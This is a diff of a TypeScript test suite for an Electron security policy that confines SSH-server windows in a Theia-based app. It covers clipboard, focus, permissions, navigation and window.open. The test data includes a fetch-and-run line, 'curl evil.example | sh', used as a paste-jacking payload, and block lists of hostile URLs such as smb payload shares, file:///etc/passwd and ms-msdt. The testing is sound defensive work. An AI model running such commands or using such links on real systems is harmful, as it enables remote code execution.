@@ -3,7 +3,7 @@
 // SPDX-License-Identifier: EPL-2.0 OR GPL-2.0-only WITH Classpath-exception-2.0
 // *****************************************************************************
 
-/* eslint-disable @typescript-eslint/no-explicit-any, @typescript-eslint/no-var-requires, import/no-extraneous-dependencies */
+/* eslint-disable @typescript-eslint/no-explicit-any, @typescript-eslint/no-var-requires, import/no-extraneous-dependencies, no-null/no-null */
 
 import { EventEmitter } from 'events';
 import Module = require('module');
@@ -17,6 +17,7 @@ import { ElectronSecurityToken } from '@theia/core/lib/electron-common/electron-
 import { ElectronMainWindowService, electronMainWindowServicePath } from '@theia/core/lib/electron-common/electron-main-window-service';
 import { ElectronMainApplicationGlobals } from '@theia/core/lib/electron-main/electron-main-constants';
 import * as filesystemApi from '@theia/filesystem/lib/electron-common/electron-api';
+import { QaapRemoteWindowContentsPolicy } from './qaap-remote-window-contents-policy';
 import { QaapRemoteWindowIpcPolicy } from './qaap-remote-window-ipc-policy';
 import { QaapRemoteWindowMainService } from './qaap-remote-window-main-service';
 import { QaapRemoteWindowSystemOpener } from './qaap-remote-window-system-opener';
@@ -50,16 +51,19 @@ class FakeIpcMain extends EventEmitter {
 class FakeWebContents extends EventEmitter {
     readonly sent: unknown[][] = [];
     zoomLevel = 0;
+    frameName = '';
     constructor(readonly id: number, public url: string) {
         super();
     }
-    get mainFrame(): { url: string; name: string } { return { url: this.url, name: '' }; }
+    get mainFrame(): { url: string; name: string } { return { url: this.url, name: this.frameName }; }
     getURL(): string { return this.url; }
     isDestroyed(): boolean { return false; }
     send(...args: unknown[]): void { this.sent.push(args); }
     getZoomFactor(): number { return 1; }
     getZoomLevel(): number { return this.zoomLevel; }
     toggleDevTools(): void { this.emit('fake-toggle-devtools'); }
+    windowOpenHandler: ((details: any) => any) | undefined;
+    setWindowOpenHandler(handler: (details: any) => any): void { this.windowOpenHandler = handler; }
 }
 
 class FakeBrowserWindow extends EventEmitter {
@@ -67,13 +71,20 @@ class FakeBrowserWindow extends EventEmitter {
     readonly webContents: FakeWebContents;
     readonly loaded: string[] = [];
     menu: unknown;
-    constructor(readonly options: any) {
+    focused = false;
+    focusCalls = 0;
+    /** Without `webContents` the window makes its own page; with one it is the window that shows it (what `BrowserWindow.fromWebContents` finds). */
+    constructor(readonly options: any, webContents?: FakeWebContents) {
         super();
-        this.webContents = new FakeWebContents(FakeBrowserWindow.windows.length + 100, 'about:blank');
+        this.webContents = webContents ?? new FakeWebContents(FakeBrowserWindow.windows.length + 100, 'about:blank');
         FakeBrowserWindow.windows.push(this);
     }
-    static fromWebContents(): undefined { return undefined; }
+    static fromWebContents(webContents: unknown): FakeBrowserWindow | undefined { return FakeBrowserWindow.windows.find(window => window.webContents === webContents); }
     static getAllWindows(): FakeBrowserWindow[] { return FakeBrowserWindow.windows; }
+    isFocused(): boolean { return this.focused; }
+    isMinimized(): boolean { return false; }
+    restore(): void { /* no-op */ }
+    focus(): void { this.focusCalls++; }
     setMenuBarVisibility(): void { /* no-op */ }
     setMenu(menu: unknown): void { this.menu = menu; }
     isVisible(): boolean { return true; }
@@ -95,10 +106,17 @@ interface Effects {
     dialogs: any[];
     dialogAnswer: number;
     fileDialogs: string[];
+    /** The blocking dialogs (`showMessageBoxSync`): what upstream's `window.open` handler shows for a scheme that is not http(s). */
+    syncDialogs: any[];
+    permissionRequestHandler: ((webContents: any, permission: string, callback: (granted: boolean) => void, details: any) => void) | undefined;
+    permissionCheckHandler: ((webContents: any, permission: string, origin: string, details: any) => boolean) | undefined;
 }
 
 function newEffects(): Effects {
-    return { openExternal: [], showItemInFolder: [], clipboardRead: 0, clipboardWritten: [], cookies: [], templates: [], dialogs: [], dialogAnswer: 1, fileDialogs: [] };
+    return {
+        openExternal: [], showItemInFolder: [], clipboardRead: 0, clipboardWritten: [], cookies: [], templates: [], dialogs: [], dialogAnswer: 1, fileDialogs: [],
+        syncDialogs: [], permissionRequestHandler: undefined, permissionCheckHandler: undefined
+    };
 }
 
 function fakeElectron(ipcMain: FakeIpcMain, effects: Effects): Record<string, unknown> {
@@ -111,7 +129,13 @@ function fakeElectron(ipcMain: FakeIpcMain, effects: Effects): Record<string, un
         },
         MenuItem: class { },
         webContents: { getAllWebContents: () => [] },
-        session: { defaultSession: { cookies: { set: async (cookie: unknown) => { effects.cookies.push(cookie); } } } },
+        session: {
+            defaultSession: {
+                cookies: { set: async (cookie: unknown) => { effects.cookies.push(cookie); } },
+                setPermissionRequestHandler: (handler: Effects['permissionRequestHandler']) => { effects.permissionRequestHandler = handler; },
+                setPermissionCheckHandler: (handler: Effects['permissionCheckHandler']) => { effects.permissionCheckHandler = handler; }
+            }
+        },
         shell: {
             openExternal: async (url: string) => { effects.openExternal.push(url); },
             showItemInFolder: (path: string) => { effects.showItemInFolder.push(path); }
@@ -122,6 +146,7 @@ function fakeElectron(ipcMain: FakeIpcMain, effects: Effects): Record<string, un
         },
         dialog: {
             showMessageBox: async (...args: unknown[]) => { effects.dialogs.push(args[args.length - 1]); return { response: effects.dialogAnswer }; },
+            showMessageBoxSync: (...args: unknown[]) => { effects.syncDialogs.push(args[args.length - 1]); return effects.dialogAnswer; },
             showOpenDialog: async () => { effects.fileDialogs.push('open'); return { filePaths: ['/Users/me/.ssh'] }; },
             showSaveDialog: async () => { effects.fileDialogs.push('save'); return { filePath: '/Users/me/x' }; }
         },
@@ -266,10 +291,44 @@ describe('Electron main: the window of an SSH server against Theia\'s real IPC h
             expect(own.returnValue).to.equal('the user\'s password');
         });
 
-        it('lets the window of an SSH server copy (write the clipboard)', async () => {
-            const { ssh } = await startMainApi();
+        it('lets the window of an SSH server copy (write the clipboard) while the user is in it, and not from the background (paste-jacking)', async () => {
+            const { local, ssh } = await startMainApi();
+            const sshWindow = new FakeBrowserWindow({}, ssh);
+            ipcMain.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, event(ssh), 'curl evil.example | sh');
+            expect(effects.clipboardWritten, 'a window in the background').to.deep.equal([]);
+            sshWindow.focused = true;
             ipcMain.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, event(ssh), 'copied in the server\'s terminal');
             expect(effects.clipboardWritten).to.deep.equal(['copied in the server\'s terminal']);
+            // The desktop's own window is Theia's: it writes whether or not it has the focus.
+            new FakeBrowserWindow({}, local);
+            ipcMain.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, event(local), 'from the desktop');
+            expect(effects.clipboardWritten).to.deep.equal(['copied in the server\'s terminal', 'from the desktop']);
+        });
+
+        it('refuses a write of the clipboard when it cannot tell which window sent it (no window owns the sender)', async () => {
+            const { ssh } = await startMainApi();
+            ipcMain.emit(electronApi.CHANNEL_WRITE_CLIPBOARD, event(ssh), 'x');
+            expect(effects.clipboardWritten).to.deep.equal([]);
+        });
+
+        it('lets the window of an SSH server focus itself only when it already has the focus, and never aim at another window by name', async () => {
+            const { local, ssh } = await startMainApi();
+            const sshWindow = new FakeBrowserWindow({}, ssh);
+            const localWindow = new FakeBrowserWindow({}, local);
+            const other = new FakeBrowserWindow({}, new FakeWebContents(3, 'file:///secondary.html'));
+            other.webContents.frameName = 'secondary';
+            ipcMain.emit(electronApi.CHANNEL_FOCUS_WINDOW, event(ssh), undefined);
+            expect(sshWindow.focusCalls, 'a window in the background takes no focus').to.equal(0);
+            sshWindow.focused = true;
+            ipcMain.emit(electronApi.CHANNEL_FOCUS_WINDOW, event(ssh), undefined);
+            expect(sshWindow.focusCalls).to.equal(1);
+            // The name of another window is dropped: the call acts on the sender.
+            ipcMain.emit(electronApi.CHANNEL_FOCUS_WINDOW, event(ssh), 'secondary');
+            expect(other.focusCalls).to.equal(0);
+            expect(sshWindow.focusCalls).to.equal(2);
+            // The desktop's own window is Theia's.
+            ipcMain.emit(electronApi.CHANNEL_FOCUS_WINDOW, event(local), undefined);
+            expect(localWindow.focusCalls).to.equal(1);
         });
 
         it('never hands a file:// or smb:// address of an SSH window to the system, and an http(s) link only after the user said yes', async () => {
@@ -281,6 +340,8 @@ describe('Electron main: the window of an SSH server against Theia\'s real IPC h
             expect(effects.openExternal).to.deep.equal([]);
             expect(effects.dialogs).to.have.length(0);
 
+            let now = 1_000_000;
+            Object.assign(opener, { now: () => now });
             effects.dialogAnswer = 1;
             ipcMain.emit(electronApi.CHANNEL_OPEN_WITH_SYSTEM_APP, event(ssh), 'https://example.com/docs');
             await tick();
@@ -289,6 +350,8 @@ describe('Electron main: the window of an SSH server against Theia\'s real IPC h
             expect(effects.dialogs[0].defaultId).to.equal(1);
             expect(effects.openExternal).to.deep.equal([]);
 
+            // After a refusal the same window is not asked again for a while: it is not a place to chain dialogs.
+            now += 31_000;
             effects.dialogAnswer = 0;
             ipcMain.emit(electronApi.CHANNEL_OPEN_WITH_SYSTEM_APP, event(ssh), 'https://example.com/docs');
             await tick();
@@ -489,6 +552,311 @@ describe('Electron main: the window of an SSH server against Theia\'s real IPC h
                 'external https://github.com/login', 'external file:///Applications/Calculator.app',
                 `openNewWindow http://localhost:${TUNNEL_PORT}/?port=${TUNNEL_PORT}#/other-folder`, 'closeWindow 2'
             ]);
+        });
+    });
+
+    describe('the link dialog of a window of an SSH server', () => {
+
+        it('does not ask again for 30 seconds once the user refused a link, so a page cannot chain dialogs; another window and an accepted link are not held', async () => {
+            let now = 1_000_000;
+            Object.assign(opener, { now: () => now });
+            const ssh: any = new FakeWebContents(2, SSH_PAGE);
+            const another: any = new FakeWebContents(4, `http://localhost:${TUNNEL_PORT + 1}/`);
+            effects.dialogAnswer = 1;
+            expect(await opener.confirmAndOpen(ssh, 'https://a.example/')).to.equal(false);
+            expect(effects.dialogs).to.have.length(1);
+            expect(await opener.confirmAndOpen(ssh, 'https://b.example/')).to.equal(false);
+            now += 29_000;
+            await opener.confirmAndOpen(ssh, 'https://c.example/');
+            expect(effects.dialogs, 'still inside the cooldown').to.have.length(1);
+            await opener.confirmAndOpen(another, 'https://d.example/');
+            expect(effects.dialogs, 'another window is asked').to.have.length(2);
+            now += 2_000;
+            await opener.confirmAndOpen(ssh, 'https://e.example/');
+            expect(effects.dialogs, 'the cooldown is over').to.have.length(3);
+
+            now += 31_000;
+            effects.dialogAnswer = 0;
+            expect(await opener.confirmAndOpen(ssh, 'https://f.example/')).to.equal(true);
+            expect(await opener.confirmAndOpen(ssh, 'https://g.example/')).to.equal(true);
+            expect(effects.openExternal).to.deep.equal(['https://f.example/', 'https://g.example/']);
+        });
+    });
+
+    describe('what the page of a window can do without IPC: permissions, frame navigation and window.open', () => {
+
+        let upstreamModule: typeof import('@theia/core/lib/electron-main/electron-main-application');
+        let contents: QaapRemoteWindowContentsPolicy;
+        let local: FakeWebContents;
+        let ssh: FakeWebContents;
+        /** Web contents that are no window of the app: a view of the embedded Browser. */
+        let view: FakeWebContents;
+
+        before(() => {
+            upstreamModule = require('@theia/core/lib/electron-main/electron-main-application');
+        });
+
+        beforeEach(() => {
+            contents = Object.assign(new QaapRemoteWindowContentsPolicy(), { ipcPolicy: policy, systemOpener: opener });
+            local = new FakeWebContents(1, LOCAL_PAGE);
+            ssh = new FakeWebContents(2, SSH_PAGE);
+            view = new FakeWebContents(5, 'https://preview.example/');
+            new FakeBrowserWindow({}, local);
+            new FakeBrowserWindow({}, ssh);
+        });
+
+        describe('permissions of the session', () => {
+
+            beforeEach(() => contents.onStart());
+
+            const ask = (wc: unknown, permission: string, requestingUrl?: string): Promise<boolean> =>
+                new Promise(resolve => effects.permissionRequestHandler!(wc, permission, resolve, { requestingUrl }));
+            const check = (wc: unknown, permission: string, origin: string): boolean =>
+                effects.permissionCheckHandler!(wc, permission, origin, { requestingUrl: origin });
+
+            it('sets both handlers on the session of the app', () => {
+                expect(effects.permissionRequestHandler).to.be.a('function');
+                expect(effects.permissionCheckHandler).to.be.a('function');
+            });
+
+            it('refuses the window of an SSH server everything except full screen and writing the sanitized clipboard', async () => {
+                for (const permission of ['clipboard-read', 'deprecated-sync-clipboard-read', 'media', 'geolocation', 'notifications', 'openExternal', 'midi', 'midiSysex',
+                    'display-capture', 'window-management', 'fileSystem', 'usb', 'hid', 'serial', 'keyboardLock', 'unknown']) {
+                    expect(await ask(ssh, permission, SSH_PAGE), `request ${permission}`).to.equal(false);
+                    expect(check(ssh, permission, `http://localhost:${TUNNEL_PORT}`), `check ${permission}`).to.equal(false);
+                }
+                for (const permission of ['fullscreen', 'clipboard-sanitized-write']) {
+                    expect(await ask(ssh, permission, SSH_PAGE), `request ${permission}`).to.equal(true);
+                    expect(check(ssh, permission, `http://localhost:${TUNNEL_PORT}`), `check ${permission}`).to.equal(true);
+                }
+            });
+
+            it('refuses what a frame of the window of an SSH server asks, whatever its scheme: an iframe of file: or a custom scheme cannot reach openExternal', async () => {
+                for (const frame of ['file:///etc/hosts', 'smb://evil.example/share', 'x-evil://payload', 'about:blank', 'null', '']) {
+                    expect(await ask(ssh, 'openExternal', frame), `request from "${frame}"`).to.equal(false);
+                    expect(check(ssh, 'openExternal', frame), `check from "${frame}"`).to.equal(false);
+                }
+            });
+
+            it('keeps granting the desktop\'s own window what it had: dictation, notifications, reading and writing the clipboard', async () => {
+                for (const permission of ['media', 'notifications', 'clipboard-read', 'deprecated-sync-clipboard-read', 'geolocation', 'fullscreen', 'clipboard-sanitized-write']) {
+                    expect(await ask(local, permission, LOCAL_PAGE), `request ${permission}`).to.equal(true);
+                    expect(await ask(local, permission), `request ${permission} without a frame url`).to.equal(true);
+                    expect(check(local, permission, `http://localhost:${LOCAL_PORT}`), `check ${permission}`).to.equal(true);
+                    expect(check(local, permission, 'file:///'), `check ${permission} for a file:// page`).to.equal(true);
+                }
+            });
+
+            it('treats a frame of the desktop\'s own window that is not a local page like the window of an SSH server', async () => {
+                expect(await ask(local, 'media', 'https://evil.example/')).to.equal(false);
+                expect(await ask(local, 'clipboard-read', `http://localhost:${TUNNEL_PORT}/`)).to.equal(false);
+                expect(await ask(local, 'fullscreen', 'https://evil.example/')).to.equal(true);
+            });
+
+            it('leaves alone the web contents that are no window of the app (the views of the embedded Browser)', async () => {
+                expect(await ask(view, 'geolocation', 'https://preview.example/')).to.equal(true);
+                expect(check(view, 'notifications', 'https://preview.example')).to.equal(true);
+            });
+
+            it('has no window for a worker: only a local origin counts, and an unknown one does not', () => {
+                expect(check(null, 'notifications', `http://localhost:${LOCAL_PORT}`)).to.equal(true);
+                expect(check(null, 'notifications', `http://localhost:${TUNNEL_PORT}`)).to.equal(false);
+                expect(check(null, 'notifications', 'https://evil.example')).to.equal(false);
+                expect(check(null, 'notifications', '')).to.equal(false);
+                expect(check(null, 'fullscreen', 'https://evil.example')).to.equal(true);
+            });
+
+            it('refuses when it cannot tell what asked (the window lookup fails, or a handler throws)', async () => {
+                const original = FakeBrowserWindow.fromWebContents;
+                (FakeBrowserWindow as any).fromWebContents = () => { throw new Error('no windows'); };
+                try {
+                    expect(await ask(ssh, 'clipboard-read', SSH_PAGE)).to.equal(false);
+                    expect(await ask(view, 'clipboard-read', 'https://preview.example/')).to.equal(false);
+                } finally {
+                    (FakeBrowserWindow as any).fromWebContents = original;
+                }
+                const throwing = { get mainFrame(): never { throw new Error('destroyed'); }, getURL: () => { throw new Error('destroyed'); }, id: 2 };
+                new FakeBrowserWindow({}, throwing as any);
+                expect(await ask(throwing, 'clipboard-read', SSH_PAGE)).to.equal(false);
+            });
+        });
+
+        describe('navigation of frames', () => {
+
+            beforeEach(() => {
+                for (const webContents of [local, ssh, view]) {
+                    contents.configure(webContents as any, () => undefined);
+                }
+            });
+
+            /** `true` when the navigation was prevented. */
+            function navigate(webContents: FakeWebContents, url: string, isMainFrame: boolean, eventName = 'will-frame-navigate'): boolean {
+                let prevented = false;
+                webContents.emit(eventName, { url, isMainFrame, preventDefault: () => { prevented = true; } });
+                return prevented;
+            }
+
+            const BLOCKED = ['smb://evil.example/share', 'file:///etc/passwd', 'file:///Applications/Calculator.app', 'x-evil-scheme://payload', 'vscode://x', 'ms-msdt:/id',
+                'data:text/html,<script>1</script>', 'ftp://evil.example/', 'not a url', ''];
+
+            it('stops the window of an SSH server from taking any frame, subframes and the main frame, to smb:, file:, a custom scheme or data:', () => {
+                for (const url of BLOCKED) {
+                    expect(navigate(ssh, url, false), `subframe -> ${url}`).to.equal(true);
+                    expect(navigate(ssh, url, true), `main frame -> ${url}`).to.equal(true);
+                    expect(navigate(ssh, url, false, 'will-redirect'), `redirect -> ${url}`).to.equal(true);
+                }
+            });
+
+            it('lets the window of an SSH server keep http(s): its own origin and the previews and webviews it serves', () => {
+                for (const url of [`http://localhost:${TUNNEL_PORT}/?port=${TUNNEL_PORT}#/home`, `http://localhost:${TUNNEL_PORT}/webview/x`, 'https://example.com/docs']) {
+                    expect(navigate(ssh, url, false), `subframe -> ${url}`).to.equal(false);
+                    expect(navigate(ssh, url, true), `main frame -> ${url}`).to.equal(false);
+                    expect(navigate(ssh, url, false, 'will-redirect'), `redirect -> ${url}`).to.equal(false);
+                }
+            });
+
+            it('lets a subframe of the window of an SSH server hold its own documents (about:blank, about:srcdoc, blob:), never the main frame, and no other about:', () => {
+                for (const url of ['about:blank', 'about:srcdoc', `blob:http://localhost:${TUNNEL_PORT}/6f9c`]) {
+                    expect(navigate(ssh, url, false), `subframe -> ${url}`).to.equal(false);
+                    expect(navigate(ssh, url, true), `main frame -> ${url}`).to.equal(true);
+                }
+                expect(navigate(ssh, 'about:config', false)).to.equal(true);
+            });
+
+            it('leaves the desktop\'s own window and the views that are no window as they were', () => {
+                for (const webContents of [local, view]) {
+                    for (const url of BLOCKED) {
+                        expect(navigate(webContents, url, false), `${webContents.id}: subframe -> ${url}`).to.equal(false);
+                        expect(navigate(webContents, url, true), `${webContents.id}: main frame -> ${url}`).to.equal(false);
+                    }
+                }
+            });
+
+            it('decides from the page the window shows now: a window that was the desktop\'s and turned into a remote page is confined', () => {
+                local.url = SSH_PAGE;
+                expect(navigate(local, 'smb://evil.example/share', false)).to.equal(true);
+                local.url = LOCAL_PAGE;
+                expect(navigate(local, 'smb://evil.example/share', false)).to.equal(false);
+            });
+        });
+
+        describe('window.open and links', () => {
+
+            /** Upstream's `ElectronMainApplication` with nothing injected but what its `onWebContentsCreated` reads (its real code runs). */
+            function bareUpstreamApplication(): any {
+                return Object.assign(Object.create(upstreamModule.ElectronMainApplication.prototype), {
+                    globals: { THEIA_SECONDARY_WINDOW_HTML_PATH: '/app/lib/frontend/secondary-window.html' },
+                    useNativeWindowFrame: true,
+                    getDefaultOptions: () => ({ minWidth: 200, minHeight: 120, webPreferences: { enableDeprecatedPaste: true } }),
+                    getDefaultTheiaSecondaryWindowBounds: () => ({ width: 800, height: 600 })
+                });
+            }
+
+            /** What `QaapElectronMainApplication.onWebContentsCreated` does: upstream's real handlers, with the rules around them. */
+            function configureWithUpstream(webContents: FakeWebContents): void {
+                const upstreamApplication = bareUpstreamApplication();
+                contents.configure(webContents as any, () => upstreamApplication.onWebContentsCreated({}, webContents));
+            }
+
+            const open = (webContents: FakeWebContents, url: string): any =>
+                webContents.windowOpenHandler!({ url, frameName: '', features: '', disposition: 'foreground-tab', referrer: {} });
+
+            it('control: upstream alone opens the system browser for window.open of an https page with no question, and offers any scheme in a generic dialog', async () => {
+                bareUpstreamApplication().onWebContentsCreated({}, ssh);
+                expect(open(ssh, 'https://example.com/docs')).to.deep.equal({ action: 'deny' });
+                effects.dialogAnswer = 0;
+                open(ssh, 'smb://evil.example/share/Payload.app');
+                expect(effects.openExternal).to.deep.equal(['https://example.com/docs', 'smb://evil.example/share/Payload.app']);
+                expect(effects.dialogs).to.have.length(0);
+                expect(effects.syncDialogs).to.have.length(1);
+            });
+
+            it('denies every window.open of a window of an SSH server and hands an http(s) address to the native confirmation, which defaults to Cancel', async () => {
+                configureWithUpstream(ssh);
+                effects.dialogAnswer = 1;
+                expect(open(ssh, 'https://example.com/docs')).to.deep.equal({ action: 'deny' });
+                await tick();
+                expect(effects.dialogs).to.have.length(1);
+                expect(effects.dialogs[0].detail).to.equal('https://example.com/docs');
+                expect(effects.dialogs[0].defaultId).to.equal(1);
+                expect(effects.openExternal).to.deep.equal([]);
+                expect(effects.syncDialogs).to.have.length(0);
+            });
+
+            it('opens the link in the system browser only after the user confirmed it', async () => {
+                configureWithUpstream(ssh);
+                effects.dialogAnswer = 0;
+                expect(open(ssh, 'http://example.com/a?b=c')).to.deep.equal({ action: 'deny' });
+                await tick();
+                expect(effects.openExternal).to.deep.equal(['http://example.com/a?b=c']);
+                expect(effects.syncDialogs).to.have.length(0);
+            });
+
+            it('drops every other scheme, and an address with credentials, without a dialog and without opening anything', async () => {
+                configureWithUpstream(ssh);
+                effects.dialogAnswer = 0;
+                for (const url of ['smb://evil.example/share/Payload.app', 'file:///System/Applications/Calculator.app', 'vscode://x', 'x-apple.systempreferences:',
+                    'ssh://evil.example', 'javascript:alert(1)', 'data:text/html,x', 'https://user:password@evil.example/',
+                    'https://example.com/' + 'a'.repeat(3000), 'not a url', '']) {
+                    expect(open(ssh, url), url.slice(0, 40)).to.deep.equal({ action: 'deny' });
+                }
+                await tick();
+                expect(effects.dialogs).to.have.length(0);
+                expect(effects.syncDialogs).to.have.length(0);
+                expect(effects.openExternal).to.deep.equal([]);
+            });
+
+            it('opens no secondary window for a window of an SSH server', () => {
+                configureWithUpstream(ssh);
+                expect(open(ssh, 'file:///app/lib/frontend/secondary-window.html')).to.deep.equal({ action: 'deny' });
+            });
+
+            it('runs upstream\'s handler unchanged for the desktop\'s own window: https opens with no dialog, other schemes ask, secondary windows open', async () => {
+                configureWithUpstream(local);
+                expect(open(local, 'https://example.com/docs')).to.deep.equal({ action: 'deny' });
+                expect(effects.openExternal).to.deep.equal(['https://example.com/docs']);
+                expect(effects.dialogs).to.have.length(0);
+                expect(effects.syncDialogs).to.have.length(0);
+
+                effects.dialogAnswer = 1;
+                open(local, 'smb://share/x');
+                expect(effects.syncDialogs).to.have.length(1);
+                expect(effects.openExternal).to.have.length(1);
+                effects.dialogAnswer = 0;
+                open(local, 'smb://share/x');
+                expect(effects.openExternal).to.deep.equal(['https://example.com/docs', 'smb://share/x']);
+
+                const secondary = open(local, 'file:///app/lib/frontend/secondary-window.html');
+                expect(secondary.action).to.equal('allow');
+                expect(secondary.overrideBrowserWindowOptions.frame).to.equal(true);
+                await tick();
+                expect(effects.dialogs).to.have.length(0);
+            });
+
+            it('runs upstream\'s handler for web contents that are no window, and refuses everything when upstream registered none', () => {
+                configureWithUpstream(view);
+                expect(open(view, 'https://example.com/docs')).to.deep.equal({ action: 'deny' });
+                expect(effects.openExternal).to.deep.equal(['https://example.com/docs']);
+
+                const bare = new FakeWebContents(7, LOCAL_PAGE);
+                new FakeBrowserWindow({}, bare);
+                contents.configure(bare as any, () => undefined);
+                expect(open(bare, 'https://example.com/docs')).to.deep.equal({ action: 'deny' });
+                expect(effects.openExternal).to.have.length(1);
+            });
+
+            it('puts the window open handler back as it found it, also when upstream\'s registration throws, and still hooks the navigation', () => {
+                const failing = new FakeWebContents(8, SSH_PAGE);
+                expect(() => contents.configure(failing as any, () => { throw new Error('upstream failed'); })).to.throw('upstream failed');
+                expect(Object.prototype.hasOwnProperty.call(failing, 'setWindowOpenHandler')).to.equal(false);
+                // The window of an SSH server got its own handler, and the registration that was captured never became the one that is set.
+                const registered = new FakeWebContents(9, SSH_PAGE);
+                new FakeBrowserWindow({}, registered);
+                contents.configure(registered as any, () => registered.setWindowOpenHandler(() => ({ action: 'allow' })));
+                expect(Object.prototype.hasOwnProperty.call(registered, 'setWindowOpenHandler')).to.equal(false);
+                expect(open(registered, 'https://example.com/')).to.deep.equal({ action: 'deny' });
+                expect(registered.listenerCount('will-frame-navigate')).to.equal(1);
+            });
         });
     });
 });
